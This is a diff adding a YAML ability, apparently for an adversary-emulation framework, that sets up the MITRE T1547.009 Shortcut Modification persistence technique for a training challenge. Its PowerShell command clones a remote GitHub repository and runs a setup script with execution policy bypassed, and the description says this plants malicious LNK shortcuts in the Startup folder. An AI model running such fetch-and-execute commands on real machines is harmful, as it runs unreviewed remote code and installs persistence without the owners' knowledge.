@@ -1,0 +1,16 @@
+id: t1547-009-shortcut-modification
+name: T1547.009 Shortcut Modification Setup
+description: Plants malicious LNK shortcuts in Startup folder for T1547.009
+tactic: persistence
+technique_id: T1547
+technique_name: Boot/Logon Autostart Execution
+sub_technique: "Shortcut Modification"
+tag: "mitre"
+executors:
+  - name: psh
+    platform: windows
+    command: |
+      if (-not (Test-Path "C:\Temp\PE-challenges")) { git clone https://github.com/hacktifytechnologies/Persistence "C:\Temp\PE-challenges" } else { git -C "C:\Temp\PE-challenges" pull --quiet }
+      powershell -ExecutionPolicy Bypass -File "C:\Temp\PE-challenges\T1547.009-Shortcut_Modification\setup.ps1"
+    payloads: []
+    parsers: []
